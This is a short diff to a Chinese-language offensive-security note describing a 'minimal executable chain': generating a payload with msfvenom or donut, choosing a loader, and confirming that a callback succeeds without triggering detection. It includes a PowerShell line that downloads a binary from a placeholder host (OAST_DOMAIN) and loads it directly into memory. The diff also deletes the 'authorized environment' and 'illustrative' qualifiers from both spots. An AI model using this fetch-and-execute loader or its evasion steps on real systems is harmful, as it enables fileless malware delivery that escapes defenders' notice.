@@ -11,14 +11,14 @@
 ## 最小可执行串
 
 ```text
-1. 生成载荷（msfvenom/donut 等，授权环境）
+1. 生成载荷（msfvenom/donut 等）
 2. 选加载器：本地/远程/PE 转换
 3. 执行前记录：进程链、命令行、内存属性
 4. 执行后验证：回连成功，且检测面未被命中
 ```
 
 ```powershell
-# 远程拉取 + 内存执行（示意，授权环境）
+# 远程拉取 + 内存执行
 $b = (New-Object Net.WebClient).DownloadData('http://OAST_DOMAIN/p.bin')
 [Reflection.Assembly]::Load($b)
 ```
